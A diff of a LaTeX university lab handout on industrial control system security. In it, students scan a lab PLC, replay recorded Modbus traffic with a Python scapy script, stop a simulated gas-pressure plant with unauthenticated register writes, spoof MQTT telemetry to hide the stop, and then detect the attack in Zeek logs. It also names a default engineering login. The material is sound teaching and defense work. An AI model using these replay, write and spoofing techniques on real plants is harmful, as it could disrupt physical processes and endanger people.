@@ -17,33 +17,35 @@
 % --------------------------------------------------------------------
 \begin{goalbox}
 Stand in the attacker's shoes for one afternoon. You will scan the lab
-PLC, baseline its ``normal'', record and replay its own traffic, then
-write malicious values that drive the process out of its safe band
-while the HMI keeps reporting healthy numbers. Finally, you will turn
-around and find your own attack in Zeek's logs -- the way a real SOC
-analyst would. Every step here mirrors an incident from the
-threat-landscape lecture (Stuxnet, Industroyer, TRITON, CyberAv3ngers).
+PLC, baseline its ``normal'', record its traffic and replay it -- reads
+and a real command -- then stop the plant while the plant's telemetry
+keeps reporting healthy numbers. Finally, you will turn around and find
+your own attack in Zeek's logs -- the way a real SOC analyst would.
+Every step here mirrors an incident from the threat-landscape lecture
+(Stuxnet, Industroyer, TRITON, CyberAv3ngers).
 \end{goalbox}
 
 \begin{warnbox}
 \textbf{Lab containers only.} The techniques below are deliberately
 offensive (unauthenticated Modbus writes, traffic replay, network
-scanning). You may execute them \emph{only} against the lab stack on
-the private \texttt{172.28.0.0/16} bridge network. Running any of
-them against equipment you do not own is, in most jurisdictions, a
-criminal offence under computer-misuse law and -- for OT in particular
--- can also kill people. The lab plant cannot. Real plants can.
+scanning). You may execute them \emph{only} against the course lab on
+its internal network \texttt{172.18.0.0/24}. Running any of them
+against equipment you do not own is, in most jurisdictions, a criminal
+offence under computer-misuse law and -- for OT in particular -- can
+also kill people. The lab plant cannot. Real plants can.
 \end{warnbox}
 
 % --------------------------------------------------------------------
 \section*{Background -- what this lab simulates}
 
-The lab stack runs a tiny conveyor controller as a ladder-logic
-program (\texttt{conveyor.st}) on the OpenPLC runtime. For IT-minded
+The lab plant is \textbf{CybICS}, a gas-pressure process: a gas
+storage tank (GST) is refilled from a supply, a compressor moves gas
+into a high-pressure tank (HPT), a system valve feeds the consumer. A
+mechanical blowout valve vents the HPT above 220\,bar. For IT-minded
 readers, the rough analogy is:
 
 \begin{itemize}\setlength{\itemsep}{1pt}
-  \item \textbf{The PLC} (OpenPLC at \texttt{172.28.0.10}, port 502)
+  \item \textbf{The PLC} (OpenPLC at \texttt{172.18.0.3}, port 502)
         is a tiny embedded server. Instead of HTTP it speaks
         \textbf{Modbus TCP} -- an unauthenticated request/response
         protocol from 1979. Think ``HTTP/1.0 with no TLS, no
@@ -52,26 +54,29 @@ readers, the rough analogy is:
         (16-bit words) are the PLC's memory. They are addressable
         over the network the way a Redis key is addressable: anyone
         who can reach port 502 can read \emph{and write} them.
-  \item \textbf{The ladder program} is the application logic. It runs
-        every 20\,ms in an infinite loop -- read inputs, compute,
-        write outputs. Think of it as a single-threaded event loop
-        with a guaranteed maximum jitter.
-  \item \textbf{The HMI} (Human--Machine Interface) is the operator's
-        web dashboard. It pulls live values from the PLC over Modbus.
-        For this lab, OpenPLC's built-in \emph{Monitoring} page
-        (\url{http://127.0.0.1:8080}) is your HMI.
+  \item \textbf{The PLC program} (\texttt{cybICS.st}) is the
+        application logic. It runs every 50\,ms in an infinite loop --
+        read inputs, compute, write outputs. Think of it as a
+        single-threaded event loop with a guaranteed maximum jitter.
+        The process simulation plays the field I/O: it writes the
+        measured pressures into the PLC about 50 times a second.
+  \item \textbf{The HMI} (FUXA, \url{http://127.0.0.1:1881}) is the
+        operator's web dashboard. It polls the PLC over Modbus once a
+        second. An \textbf{IIoT edge gateway} does the same and
+        publishes the values on an MQTT broker, where a remote
+        dashboard or a cloud service would read them.
 \end{itemize}
 
 The \emph{Stuxnet shape} we will reproduce, in miniature, has three
 moves:
 \begin{enumerate}\setlength{\itemsep}{1pt}
-  \item \textbf{Learn what normal looks like} (passive recon, then
-        polling for a baseline).
-  \item \textbf{Replay} a slice of legitimate traffic so the wire
-        looks normal while you act.
+  \item \textbf{Learn what normal looks like} (active recon, then a
+        recording of normal traffic as the baseline).
+  \item \textbf{Replay} recorded traffic: reads, so the wire looks
+        normal, and a recorded command, which still works.
   \item \textbf{Write to two places at once}: the variable that drives
-        the process and the variable the operator sees. The first
-        breaks the plant; the second hides it.
+        the process and the values the remote operator sees. The first
+        stops the plant; the second tries to hide it.
 \end{enumerate}
 
 \noindent Real-world anchor: at Natanz, Stuxnet recorded $\sim$21~seconds of
@@ -84,62 +89,65 @@ for the entire attack window (Falliere, Murchu, Chien,
 % --------------------------------------------------------------------
 \section*{Pre-flight}
 
-\begin{stepbox}{0 -- Bring the stack up}
-From the repository root:
+\begin{stepbox}{0 -- Bring the lab up}
+On your computer, from the repository root:
 \begin{lstlisting}[language=bash]
 cd bachelor/labs/_stack
-docker compose up -d
-docker compose ps
+./lab up
+./lab check
 \end{lstlisting}
-You should see at least \texttt{is-openplc}, \texttt{is-zeek},
-\texttt{is-student}, \texttt{is-opcua}, \texttt{is-mqtt} in
-state \texttt{Up}. The \texttt{is-openplc-init} container is
-expected to be \texttt{Exited (0)} -- that one is a single-shot
-bootstrap that uploads \texttt{conveyor.st} and starts the PLC.
-
-Verify the conveyor program is actually running:
+\texttt{./lab check} must end with \texttt{The lab is healthy and
+contained.} Then open the attacker terminal
+(\url{http://127.0.0.1:7681}, or \texttt{./lab shell}): that is
+\texttt{172.18.0.100}, where every command of this lab runs unless the
+step says otherwise. Open the HMI (\url{http://127.0.0.1:1881}) in a
+second tab and keep it in view. Check that the PLC answers:
 \begin{lstlisting}[language=bash]
-docker compose exec student curl -s http://172.28.0.10:8080/login \
-  -o /dev/null -w "HTTP %{http_code}\n"
+python3 /labs/scripts/modbus_read.py
 \end{lstlisting}
-Expected: \texttt{HTTP 200}.
+Expected: one line with \texttt{stop 0} and the two pressures.
 \end{stepbox}
 
 % --------------------------------------------------------------------
 \section*{Part 1 -- Reconnaissance}
 
 \begin{stepbox}{1.1 -- Nmap the PLC}
-Open a shell in the student container and scan the PLC:
 \begin{lstlisting}[language=bash]
-docker compose exec student bash
-# inside the container:
-nmap -sV -p 1-10000 172.28.0.10
+nmap -sV -p 1-10000 172.18.0.3
 \end{lstlisting}
-\textit{Expected output (abridged):}
+\textit{Expected output (abridged; takes about a minute):}
 \begin{lstlisting}
-PORT     STATE SERVICE VERSION
-502/tcp  open  modbus  Modbus TCP
-8080/tcp open  http    Werkzeug httpd 1.0.1 (Python 2.7.18rc1)
+PORT     STATE SERVICE  VERSION
+102/tcp  open  iso-tsap Siemens S7 PLC
+502/tcp  open  modbus   Modbus TCP
+8080/tcp open  http     Werkzeug httpd 2.3.7 (Python 3.11.2)
+8443/tcp open  ssl/http Werkzeug httpd 2.3.7 (Python 3.11.2)
 \end{lstlisting}
-Two findings worth noting:
+Findings worth noting:
 \begin{itemize}\setlength{\itemsep}{1pt}
   \item Port 502 is the IANA-registered port for \textbf{Modbus TCP}.
         Seeing it open from a generic scan is the same signal that
         \texttt{port:502} gives on Shodan -- ``probably a PLC''.
-  \item Port 8080 is the engineering UI. In a real plant the
-        engineering port has a password (sometimes the factory
-        default \texttt{1111}; see CyberAv3ngers / Aliquippa
-        2023 -- CISA \emph{AA23-335A}, 1~Dec 2023). Try
-        \texttt{openplc / openplc} -- that is the upstream default.
+  \item Port 102 is \textbf{S7comm}: the same PLC also answers the
+        Siemens protocol. Every extra protocol is another way in to
+        the same memory.
+  \item Port 8080 is the engineering web UI, 8443 a second management
+        interface over HTTPS. In a real plant the engineering port has
+        a password (sometimes the factory default \texttt{1111}; see
+        CyberAv3ngers / Aliquippa 2023 -- CISA \emph{AA23-335A},
+        1~Dec 2023). On 8080, \texttt{openplc / openplc} is the
+        upstream default. Go further: CybICS challenge \emph{The
+        Forgotten API} on the landing page
+        (\url{http://127.0.0.1:8082/ctf}).
 \end{itemize}
 \end{stepbox}
 
 \needspace{16\baselineskip}
 \begin{stepbox}{1.2 -- Modbus banner fingerprint}
 Nmap also ships an NSE script that asks the PLC who it is (function
-code 17, \emph{Report Slave ID}):
+code 17, \emph{Report Server ID}):
 \begin{lstlisting}[language=bash]
-nmap -p 502 --script modbus-discover 172.28.0.10
+nmap -p 502 --script modbus-discover 172.18.0.3
 \end{lstlisting}
 \textit{Expected output (abridged):}
 \begin{lstlisting}
@@ -167,145 +175,149 @@ the system looks like when nothing is wrong. This is the same
 reasoning that drives APM baselines in web ops: you can't say
 ``latency spiked'' until you know what the median latency is.
 
-\begin{stepbox}{2.1 -- Read every register once}
-Inside the student container:
+\begin{stepbox}{2.1 -- Read the plant and learn its map}
 \begin{lstlisting}[language=bash]
-python3 /labs/scripts/modbus_read.py
+python3 /labs/scripts/modbus_read.py -n 5
 \end{lstlisting}
-\textit{Expected output:}
+\textit{Expected output} (one line per second on screen, wrapped
+here; your values differ):
 \begin{lstlisting}
-Registers 0..9: [0, 0, 0, 0, 0, 0, 0, 0, 0, 0]
+GST  98 bar | HPT  68 bar | stop 0 | manual 0 | operational 1 | blowout 0
+   || compressor 1 | valve 1 | refill 0 | heartbeat 0
+...
 \end{lstlisting}
-The conveyor ladder does not use holding registers, so they all
-read zero. The interesting state lives in \emph{coils} (booleans).
-Read coils 0--7 directly:
-\begin{lstlisting}[language=bash]
-python3 - <<'PY'
-from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-print("coils 0..7   :", c.read_coils(0, count=8, slave=1).bits[:8])
-print("discrete 0..7:", c.read_discrete_inputs(0, count=8, slave=1).bits[:8])
-c.close()
-PY
-\end{lstlisting}
-\textit{Expected output (idle plant -- motor off, lamp off, stop and
-both guards engaged):}
-\begin{lstlisting}
-coils 0..7   : [False, False, False, False, False, False, False, False]
-discrete 0..7: [False, True, True, True, False, False, False, False]
-\end{lstlisting}
-Mapping (from \texttt{conveyor.st}):
-\begin{itemize}\setlength{\itemsep}{1pt}
-  \item \texttt{\%IX0.0} Start button -- discrete input 0
-  \item \texttt{\%IX0.1} Stop button (normally closed) -- discrete input 1
-  \item \texttt{\%IX0.2}/\texttt{\%IX0.3} Guard1/Guard2 -- discrete inputs 2--3
-  \item \texttt{\%QX0.0} Motor output -- coil 0
-  \item \texttt{\%QX0.1} Lamp (operator-visible) -- coil 1
-\end{itemize}
+Watch the HPT for a minute: in automatic mode the compressor runs below
+60\,bar and stops at 90, so the HPT saw-tooths between the two. The map
+(from \texttt{\_stack/PLANT.md}) and, as important to an attacker,
+\emph{who writes each value}:
+\begin{center}\small
+\begin{tabular}{@{}lll@{}}
+\toprule
+\textbf{Address} & \textbf{Meaning} & \textbf{Written by} \\
+\midrule
+HR 1124 / 1126 & GST / HPT pressure (bar) & the field, 50 times a second \\
+HR 1128        & \texttt{stop} (0 = run)  & setpoint (operator) \\
+HR 1130        & \texttt{manual} (0 = auto) & setpoint (operator) \\
+HR 1132 / 1134 & operational / blowout open & the field \\
+Coil 0         & heartbeat                  & the PLC, every scan \\
+Coils 1--3     & compressor, valve, refill & the PLC, every scan (auto) \\
+\bottomrule
+\end{tabular}
+\end{center}
+A write to a value the field or the PLC rewrites lasts one update at
+most (you saw it in Lab~04, Step 2.5). A write to a \emph{setpoint}
+stays.
 \end{stepbox}
 
-\begin{stepbox}{2.2 -- Sample the plant for 60 seconds}
-Run a steady poll so that (a) you have a baseline log and (b) Zeek
-sees a long stretch of legitimate traffic to contrast the attack
-with:
-\par\noindent\begin{minipage}{\linewidth}\vspace*{\medskipamount}
+\needspace{22\baselineskip}
+\begin{stepbox}{2.2 -- Record 60 seconds at the PLC}
+The attacker terminal only sees its own traffic. The lab has a capture
+point in the PLC's network stack, like a SPAN port on the PLC's switch
+port: \texttt{span}. In a terminal on your computer, in
+\texttt{bachelor/labs/\_stack}:
 \begin{lstlisting}[language=bash]
-docker compose exec -d student python3 /labs/scripts/modbus_poll_loop.py
-sleep 60
-docker compose exec student pkill -f modbus_poll_loop
+./lab shell span
+timeout 60 tcpdump -i eth0 -w /labs/captures/lab05.pcap \
+  'port 502 and not host 172.18.0.2'
 \end{lstlisting}
-\end{minipage}\par
-This is the same poll a SCADA HMI would produce -- one request every
-two seconds, function code 3 (\textit{Read Holding Registers}).
-Defenders use exactly this kind of long-running poll to build the
-``known-good'' profile that detection rules then match against
-(see Lab 08).
+(\texttt{172.18.0.2} is the process simulation: its 50 writes a second
+stand for the PLC's field wiring, not for network traffic.) While the
+capture runs, play the engineer in the attacker terminal: poll the PLC
+like an extra HMI and send one stop and one run command, as an
+operator would:
+\begin{lstlisting}[language=bash]
+python3 /labs/scripts/modbus_poll_loop.py &
+sleep 20; python3 /labs/scripts/modbus_inject.py stop
+sleep 10; python3 /labs/scripts/modbus_inject.py run
+sleep 25; pkill -f modbus_poll_loop
+\end{lstlisting}
+{\raggedright \textit{Expected:} the two \texttt{FC 06 write HR 1128} lines in the
+terminal; in the \texttt{span} shell, after 60\,s, about
+\texttt{1300 packets captured}. The file lands on your computer as
+\texttt{\_stack/captures/lab05.pcap} and in the attacker terminal as
+\texttt{/labs/captures/lab05.pcap}.\par}
+\end{stepbox}
+
+\begin{stepbox}{2.3 -- Who talks to the PLC?}
+Back in the attacker terminal, count the requests per client and
+function code:
+\begin{lstlisting}[language=bash]
+tshark -r /labs/captures/lab05.pcap -Y 'modbus && tcp.dstport==502' \
+  -T fields -e ip.src -e modbus.func_code | sort | uniq -c
+\end{lstlisting}
+\textit{Expected output} (measured; yours differ by one or two):
+\begin{lstlisting}
+     28 172.18.0.100    1
+     30 172.18.0.100    3
+      2 172.18.0.100    6
+     60 172.18.0.31     1
+     60 172.18.0.31     3
+     59 172.18.0.4      1
+     59 172.18.0.4      3
+    180 172.18.0.5      3
+\end{lstlisting}
+That is the baseline: the HMI (\texttt{.4}) and the edge gateway
+(\texttt{.31}) read registers and coils once a second, the OPC UA
+server (\texttt{.5}) reads three times a second, nobody writes -- except
+you. Look at your two writes in full:
+\begin{lstlisting}[language=bash]
+tshark -r /labs/captures/lab05.pcap -Y 'modbus.func_code==6' \
+  -T fields -e ip.src -e modbus.reference_num -e modbus.regval_uint16
+\end{lstlisting}
+\textit{Expected:} four lines, request and echo of
+\texttt{1128 1} and of \texttt{1128 0}. Defenders use exactly this kind
+of profile (who reads, who writes, how often) as the ``known-good''
+that detection rules match against (see Lab~08).
 \end{stepbox}
 
 % --------------------------------------------------------------------
+\needspace{12\baselineskip}
 \section*{Part 3 -- Record-and-replay attack}
 
-\begin{stepbox}{3.1 -- Capture 60 seconds of Modbus}
-Open a second shell into the student container and capture traffic
-on the PLC subnet while the poll loop from 2.2 runs:
-\begin{lstlisting}[language=bash]
-docker compose exec -d student tcpdump -i eth0 \
-  -w /labs/captures/lab05.pcap port 502
-docker compose exec -d student \
-  python3 /labs/scripts/modbus_poll_loop.py
-sleep 60
-docker compose exec student pkill -INT tcpdump
-docker compose exec student pkill -f modbus_poll_loop
-\end{lstlisting}
-The PCAP also lands on the host at
-\texttt{bachelor/labs/\_stack/}\allowbreak\texttt{captures/lab05.pcap} thanks to the
-volume mount.
+\begin{stepbox}{3.1 -- Replay the recorded reads}
+Replay at the \emph{application} layer: open a fresh TCP connection to
+the PLC and send the recorded Modbus requests back to it, in order.
+This is what an attacker would do from a foothold inside the OT zone --
+no special privileges required. Save the helper (\texttt{vim},
+\texttt{nano} or \texttt{cat >/tmp/replay.py <{}<"PY"}
+\ldots\texttt{PY}):
+\par\noindent\begin{minipage}{\linewidth}\vspace*{\medskipamount}
+\begin{lstlisting}[language=Python]
+import socket, sys, time, warnings
+warnings.simplefilter("ignore")              # scapy is chatty on import
+from scapy.all import rdpcap, IP, TCP, Raw
 
-Confirm you got real Modbus frames (source, destination, transaction
-ID, function code):
-\begin{lstlisting}[language=bash]
-docker compose exec student tshark -r /labs/captures/lab05.pcap \
-  -Y modbus -T fields -e ip.src -e ip.dst \
-  -e mbtcp.trans_id -e modbus.func_code | head -4
-\end{lstlisting}
-\textit{Expected output:}
-\begin{lstlisting}
-172.28.0.20     172.28.0.10     1       3
-172.28.0.10     172.28.0.20     1       3
-172.28.0.20     172.28.0.10     2       3
-172.28.0.10     172.28.0.20     2       3
-\end{lstlisting}
-\end{stepbox}
-
-\begin{stepbox}{3.2 -- Replay the capture from Python}
-The student container does not ship \texttt{tcpreplay} (and a raw
-L2 replay would not survive Docker's bridge anyway), so we replay
-at the \emph{application} layer: open a fresh TCP connection to
-the PLC and shove the Modbus PDUs back at it in order. This is
-what an attacker would do from a foothold inside the OT zone --
-no special privileges required.
-
-Save the following helper into the container and run it:
-\begin{lstlisting}[language=bash]
-docker compose exec student bash -c 'cat >/tmp/replay.py <<"PY"
-import socket, sys, time
-from scapy.all import rdpcap, Raw, TCP
-pkts = rdpcap("/labs/captures/lab05.pcap")
-mbap_pdus = []
-for p in pkts:
-    if TCP in p and Raw in p and p[TCP].dport == 502:
-        mbap_pdus.append(bytes(p[Raw].load))
-print(f"replaying {len(mbap_pdus)} Modbus PDUs")
-s = socket.create_connection(("172.28.0.10", 502), timeout=2)
-for i, pdu in enumerate(mbap_pdus):
-    s.sendall(pdu)
-    try:
-        s.recv(4096)
-    except socket.timeout:
-        pass
-    if i % 10 == 0:
-        print(f"  sent {i+1}/{len(mbap_pdus)}")
+fc = int(sys.argv[1])                        # function code to replay
+n = int(sys.argv[2]) if len(sys.argv) > 2 else None   # how many
+reqs = [bytes(p[Raw].load) for p in rdpcap("/labs/captures/lab05.pcap")
+        if Raw in p and p[TCP].dport == 502
+        and p[IP].src == "172.18.0.100" and p[Raw].load[7] == fc][:n]
+print(f"replaying {len(reqs)} recorded requests with FC {fc}")
+s = socket.create_connection(("172.18.0.3", 502), timeout=2)
+for r in reqs:
+    s.sendall(r)                             # MBAP header + PDU, as recorded
+    s.recv(260)                              # the PLC answers each one
     time.sleep(0.05)
 s.close()
 print("done")
-PY
-python3 /tmp/replay.py'
 \end{lstlisting}
-\textit{Expected output (abridged):}
+\end{minipage}\par
+Byte 7 of a Modbus TCP payload is the function code (7 bytes of MBAP
+header come first). Replay every recorded FC~3 read:
+\begin{lstlisting}[language=bash]
+python3 /tmp/replay.py 3
+\end{lstlisting}
+\textit{Expected output} (after about 4\,s):
 \begin{lstlisting}
-replaying 30 Modbus PDUs
-  sent 1/30
-  sent 11/30
-  sent 21/30
+replaying 30 recorded requests with FC 3
 done
 \end{lstlisting}
-The Monitoring page at \url{http://127.0.0.1:8080} shows no change:
-the replayed requests are reads. They carry the same function code,
-the same addresses and even the same transaction IDs as the recorded
-poll -- every single packet is ``normal''. What gives the replay away
-is its \emph{timing}: one request every 50\,ms on a fresh connection,
-against one every 2\,s in the baseline. Keep that in mind for
-Step~5.3.
+The HMI shows no change: reads have no effect on the process. They
+carry the same function code, the same addresses and even the same
+transaction IDs as the recorded poll -- every single packet is
+``normal''. What gives the replay away is its \emph{timing}: one
+request every 50\,ms on a fresh connection, against one every 2\,s in
+the baseline. Keep that in mind for Step~5.3.
 
 \emph{Real-world anchor:} this is the same trick Stuxnet used for
 its 21-second HMI deception window. The malware did not invent
@@ -314,185 +326,179 @@ The values were genuine; only \emph{when} they were shown was a
 lie.
 \end{stepbox}
 
-% --------------------------------------------------------------------
-\section*{Part 4 -- Set-point spoofing with operator deception}
-
-The replay above shows that an attacker can produce traffic in which
-every packet looks normal. Now we do something that actually moves the
-plant.
-
-\begin{stepbox}{4.1 -- Drive the motor and try to make the HMI lie}
-The conveyor ladder is \texttt{Motor := (Start OR Motor) AND Stop
-AND Guard1 AND Guard2; Lamp := Motor;}. In a clean plant, the lamp
-follows the motor -- the operator sees the lamp on \emph{iff} the
-motor is on. We will try to break that invariant by writing both
-coils from the outside.
-
-Why this matters in plain IT terms: the ladder runs every 20\,ms
-and updates \texttt{Motor} from inputs, then \texttt{Lamp} from
-\texttt{Motor}. A write of \texttt{TRUE} to coil~0 (\texttt{Motor})
-\emph{sticks}: the seal-in term treats it like a start command. A
-write to coil~1 (\texttt{Lamp}) is overwritten on the next scan, so
-it is visible for at most 20\,ms. The loop below re-writes the
-\texttt{Lamp} lie every 50\,ms or so and races the scan.
-
-Run the spoofing loop:
-\begin{lstlisting}[language=bash, belowskip=0pt]
-docker compose exec student bash -c 'cat >/tmp/spoof.py <<"PY"
-import time
-from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-# Motor (coil 0, %QX0.0): one write is enough, the seal-in keeps it.
-# Lamp (coil 1, %QX0.1): keep writing FALSE so the HMI shows "stopped".
-t_end = time.time() + 30
-n = 0
-\end{lstlisting}
-\nointerlineskip\noindent\begin{minipage}{\linewidth}\vspace*{3pt}
-\begin{lstlisting}[language=bash, aboveskip=0pt, firstnumber=last]
-while time.time() < t_end:
-    c.write_coil(address=0, value=True,  slave=1)   # Motor ON
-    c.write_coil(address=1, value=False, slave=1)   # Lamp OFF (lie)
-    n += 1
-    time.sleep(0.05)
-c.close()
-print(f"wrote {n} pairs in 30 s")
-PY
-python3 /tmp/spoof.py'
-\end{lstlisting}
-\end{minipage}\par
-While that runs (30~seconds), watch the OpenPLC \emph{Monitoring}
-page at \url{http://127.0.0.1:8080}: the \texttt{Motor (\%QX0.0)} and
-\texttt{Lamp (\%QX0.1)} rows. \texttt{Motor} goes \texttt{TRUE} at
-once and stays there. \texttt{Lamp} is \texttt{FALSE} only in the
-few milliseconds between one of your writes and the next scan, and
-the page samples the PLC only twice a second -- so it shows
-\texttt{TRUE} most of the time and flickers to \texttt{FALSE} in
-roughly one refresh out of four. The script then prints \texttt{wrote N pairs in 30 s};
-N depends on your round-trip time and cannot exceed 600 (the 50\,ms
-sleep alone caps it).
-
-\emph{The lesson:} a client that only writes values cannot hold a lie
-against a 20\,ms scan -- the logic wins. That is why Stuxnet did not
-fight the controller from outside: it changed the code running on the
-PLC and fed recorded values to the operator (see the Background
-section). When the loop ends, the motor is still running, sealed in
-by the ladder. Switch it off:
+\begin{stepbox}{3.2 -- Replay a recorded command}
+Now replay only the first recorded FC~6 write -- the engineer's
+\texttt{stop} from Step 2.2 -- and watch the HMI:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 -c '
-from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-c.write_coil(address=0, value=False, slave=1); c.close()'
-\end{lstlisting}
-\emph{Real-world anchor:} this is the small Industroyer move
-(2016, Pivnichna substation). The Industroyer IEC-101/104 modules
-sent legitimate-looking control commands; from the protocol's
-point of view nothing was wrong. The damage was in \emph{what} the
-commands asked for, not in \emph{how} they were framed.
-\end{stepbox}
-
-\begin{stepbox}{4.2 -- A safer setpoint analogue}
-In a plant with an analogue setpoint (motor RPM, valve position,
-furnace temperature) the attacker writes the \emph{target} value
-into one holding register and the \emph{displayed} value into
-another. The operator dashboard reads only the displayed register.
-
-OpenPLC exposes holding registers 0--1023; the conveyor ladder
-does not use them. Use this as a thought experiment: write 9000
-(``RPM target far above safe band'') into register~0 and 1500
-(``healthy RPM'') into register~1, then ask yourself which one the
-HMI in front of you would have plotted.
-\begin{lstlisting}[language=bash]
-python3 - <<'PY'
-from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-c.write_register(address=0, value=9000, slave=1)   # "target"
-c.write_register(address=1, value=1500, slave=1)   # "displayed"
-print(c.read_holding_registers(0, count=2, slave=1).registers)
-c.close()
-PY
+python3 /tmp/replay.py 6 1
+python3 /labs/scripts/modbus_read.py
 \end{lstlisting}
 \textit{Expected output:}
 \begin{lstlisting}
-[9000, 1500]
+replaying 1 recorded requests with FC 6
+done
+GST  94 bar | HPT  70 bar | stop 1 | manual 0 | operational 0 | blowout 0
+   || compressor 0 | valve 0 | refill 0 | heartbeat 1
 \end{lstlisting}
+The plant stops. The recorded command is as good as new: Modbus has no
+nonce, no timestamp and no session, so nothing marks it as old or as
+someone else's. Put the plant back:
+\begin{lstlisting}[language=bash]
+python3 /labs/scripts/modbus_inject.py run
+\end{lstlisting}
+\end{stepbox}
+
+% --------------------------------------------------------------------
+\section*{Part 4 -- Set-point spoofing with operator deception}
+
+The replay shows that an attacker can produce traffic in which every
+packet looks normal. Now we move the plant on purpose and try to hide
+it.
+
+\begin{stepbox}{4.1 -- Pick the variable that sticks}
+An attacker who wants the HPT to look different could write the HPT
+register. From Lab~04 you know what happens: the field rewrites it
+within 20\,ms, so the PLC and the HMI see the lie for one update at
+most. Holding a lie in an input means out-writing the field, dozens of
+times a second, and a flood like that is loud on any sensor. Go
+further: CybICS challenges \emph{Flood \& Overwrite} and \emph{Detect
+Modbus Flooding} on the landing page
+(\url{http://127.0.0.1:8082/ctf}).
+
+The quieter choice is a \textbf{setpoint}: \texttt{stop} (HR~1128)
+takes one write and stays. That is the attack of this part. The
+second half, the deception, needs a display the attacker can reach.
+The HMI reads the PLC directly, so it will show the truth. The remote
+dashboard reads MQTT -- and the broker takes anyone's messages.
+\end{stepbox}
+
+\begin{stepbox}{4.2 -- Stop the plant and make the telemetry lie}
+In a second shell (a second tab on port 7681), play the remote
+dashboard:
+\begin{lstlisting}[language=bash]
+mosquitto_sub -h 172.18.0.30 -t cybics/plc/stop \
+  -t cybics/system/operational -v
+\end{lstlisting}
+In the first shell, stop the plant and, for 20 seconds, publish the
+values of a healthy plant on the gateway's topics, twice a second:
+\begin{lstlisting}[language=bash]
+python3 /labs/scripts/modbus_inject.py stop
+python3 /labs/scripts/mqtt_publish.py cybics/plc/stop 0 -n 40 &
+python3 /labs/scripts/mqtt_publish.py cybics/system/operational 1 -n 40
+python3 /labs/scripts/modbus_inject.py run
+\end{lstlisting}
+\textit{Expected} in the dashboard shell (measured, abridged):
+\begin{lstlisting}
+cybics/plc/stop 0
+cybics/system/operational 1
+cybics/plc/stop 1
+cybics/system/operational 0
+cybics/system/operational 1
+cybics/plc/stop 0
+...
+\end{lstlisting}
+The gateway publishes the truth once a second (\texttt{stop 1},
+\texttt{operational 0}); you publish the lie twice a second. A
+dashboard that shows the last message shows a running plant two
+thirds of the time and flickers to ``stopped'' in between. The HMI
+shows STOP the whole time: it reads the PLC, not the broker.
+
+\emph{The lesson:} an attacker who can only \emph{add} messages cannot
+remove the truth -- the gateway keeps publishing it. To make a display
+lie for good, the attacker must sit in the path the display reads
+(Go further: CybICS challenge \emph{Man-in-the-Middle}) or change the
+code that produces the values. Stuxnet did the second: it ran on the
+PLC and fed recorded values to the operator (see the Background
+section).
+
+\emph{Real-world anchor:} the stop command itself is the small
+Industroyer move (2016, Pivnichna substation). The Industroyer
+IEC-101/104 modules sent legitimate-looking control commands; from the
+protocol's point of view nothing was wrong. The damage was in
+\emph{what} the commands asked for, not in \emph{how} they were
+framed.
 \end{stepbox}
 
 % --------------------------------------------------------------------
 \section*{Part 5 -- Detection: find your own attack in Zeek}
 
-The Zeek service in this stack shares OpenPLC's network namespace
-(see \texttt{docker-compose.yml}), so it sees every packet
-in and out of the PLC -- which is exactly the position a SOC's
-network sensor would occupy if it were tapped onto the OT switch.
+The Zeek sensor in this lab shares the PLC's network stack, so it sees
+every packet in and out of the PLC (except the simulation's field I/O)
+-- the position a SOC's network sensor would occupy on the PLC's
+switch port. The attacker terminal can read its logs.
 
 \begin{stepbox}{5.1 -- List what Zeek captured}
-On the host (not in the student container), still in
-\texttt{bachelor/labs/\_stack}:
 \begin{lstlisting}[language=bash]
-ls zeek-logs/
+cd /labs/zeek-logs && ls
 \end{lstlisting}
 \par\noindent\begin{minipage}{\linewidth}
-\textit{Expected output (relevant files):}
+\textit{Expected output (relevant files; scans add more):}
 \begin{lstlisting}
-conn.log
-modbus.log
-notice.log
+conn.log  known_modbus.log  modbus.log  notice.log  ...
 \end{lstlisting}
 \end{minipage}\par
 \begin{itemize}\setlength{\itemsep}{1pt}
   \item \texttt{conn.log} -- one line per TCP/UDP flow, protocol-agnostic.
-  \item \texttt{modbus.log} -- one line per Modbus request/response pair,
-        with the function code resolved.
+  \item \texttt{modbus.log} -- one line per Modbus request and response,
+        with the function code resolved (but no register address and
+        no value).
+  \item \texttt{known\_modbus.log} -- every Modbus client and server
+        Zeek has seen.
   \item \texttt{notice.log} -- one line per high-signal event. The
-        rule in \texttt{zeek/local.zeek} raises a notice on every
-        Modbus \emph{write} (function codes 5, 6, 15, 16).
+        rule in \texttt{\_stack/zeek/local.zeek} raises a notice on
+        every Modbus \emph{write} (function codes 5, 6, 15, 16).
 \end{itemize}
 \end{stepbox}
 
 \begin{stepbox}{5.2 -- Pinpoint the malicious writes}
-Modbus reads are function code 3; writes are function codes 5, 6,
-15 or 16. Pull only the writes from the spoofing window. The Zeek
-container ships \texttt{jq} and starts in its log directory, so run
-the query there:
+Modbus reads are function codes 1 and 3; writes are 5, 6, 15 or 16.
+The logs are JSON, one record per line, so \texttt{jq} filters them:
 \begin{lstlisting}[language=bash]
-docker compose exec zeek \
-  jq -c 'select(.func | test("WRITE"))' modbus.log | head
+jq -c 'select(.func | test("WRITE"))' modbus.log | tail -2
 \end{lstlisting}
 \textit{Expected output (abridged; one request and one response
 record per write, empty fields are left out):}
 \begin{lstlisting}
-{"ts":...,"id.orig_h":"172.28.0.20","id.resp_h":"172.28.0.10",
- "id.resp_p":502,"tid":1,"unit":1,"func":"WRITE_SINGLE_COIL",
+{"ts":...,"id.orig_h":"172.18.0.100","id.resp_h":"172.18.0.3",
+ "id.resp_p":502,"tid":1,"unit":1,"func":"WRITE_SINGLE_REGISTER",
  "pdu_type":"REQ"}
-{"ts":...,"id.orig_h":"172.28.0.20","id.resp_h":"172.28.0.10",
- "id.resp_p":502,"tid":1,"unit":1,"func":"WRITE_SINGLE_COIL",
+{"ts":...,"id.orig_h":"172.18.0.100","id.resp_h":"172.18.0.3",
+ "id.resp_p":502,"tid":1,"unit":1,"func":"WRITE_SINGLE_REGISTER",
  "pdu_type":"RESP"}
 \end{lstlisting}
-And the notice:
+And the notices, with the Unix epoch in \texttt{ts} turned into a
+human timestamp (UTC):
 \begin{lstlisting}[language=bash]
-docker compose exec zeek tail -n 3 notice.log
